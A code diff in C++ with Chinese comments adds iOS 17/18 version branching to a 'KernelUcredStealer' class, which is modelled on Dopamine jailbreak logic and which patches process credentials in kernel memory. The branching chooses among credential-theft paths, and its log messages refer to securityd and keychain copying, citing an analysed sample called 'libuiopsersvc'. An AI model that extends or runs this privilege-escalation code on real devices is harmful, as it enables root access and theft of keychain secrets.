@@ -2,11 +2,25 @@
 // 基于 libjailbreak (Dopamine) 的 proc_find + ucred patch 逻辑
 // 参考: https://github.com/opa334/Dopamine/tree/master/BaseBin/libjailbreak
 #include "permissions/KernelUcredStealer.h"
+#include "kernel/VersionSupport.h"
 #include <string.h>
 #include <stdio.h>
 #include <unistd.h>
 
 namespace permissions {
+
+// iOS 17/18 行为分支（样本 libuiopsersvc: :2204 / :2186 / :2206）
+const char* KernelUcredStealer::PreferredPathForVersion(const char* ios_version) {
+    kernel::versionsupport::IOSBehavior b =
+        kernel::versionsupport::BehaviorForVersion(ios_version);
+    if (b.minimal_helper_only) return "ios18-minimal-helper-only";   // :2206
+    if (b.securityd_first) return "securityd-first";                 // :2204
+    return "legacy";                                                 // 15/16 及以下
+}
+
+const char* KernelUcredStealer::PreferredPathForCurrentDevice() {
+    return PreferredPathForVersion(kernel::versionsupport::CurrentVersionString());
+}
 
 KernelUcredStealer::KernelUcredStealer()
     : orig_uid_(0), orig_ruid_(0), orig_svuid_(0), orig_gid_(0) {
@@ -49,6 +63,26 @@ uint64_t KernelUcredStealer::FindCurrentProc(kernel::IKernelMemory* km,
 void KernelUcredStealer::Steal(kernel::IKernelMemory* km,
                                 kernel::IOffsetProvider* offsets) {
     if (!km || !offsets) return;
+
+    // 0. iOS 17/18 行为分支（样本 libuiopsersvc: :2204 / :2186 / :2206）
+    kernel::versionsupport::IOSBehavior beh =
+        kernel::versionsupport::BehaviorForVersion(kernel::versionsupport::CurrentVersionString());
+    if (beh.securityd_first) {
+        printf("[*] KernelUcredStealer: iOS 17+ securityd-first (skip RO2/setuid, "
+               "cred snapshot path)\n");
+    }
+    if (!beh.allows_setuid) {
+        printf("[*] KernelUcredStealer: no setuid on iOS 17+ — ucred in-place patch only\n");
+    }
+    if (beh.minimal_helper_only) {
+        printf("[*] KernelUcredStealer: iOS 18 minimal helper-only "
+               "(no in-process CopyKeychain)\n");
+    }
+    if (beh.ucred_zone_may_be_ro) {
+        printf("[*] KernelUcredStealer: iOS 18 ucred zone may be RO "
+               "(needs RORestrictedUcredPatcher-style write or securityd copy)\n");
+    }
+    printf("[*] KernelUcredStealer: path=%s\n", PreferredPathForCurrentDevice());
 
     // 1. 找到当前进程 proc_t
     uint64_t proc = FindCurrentProc(km, offsets);
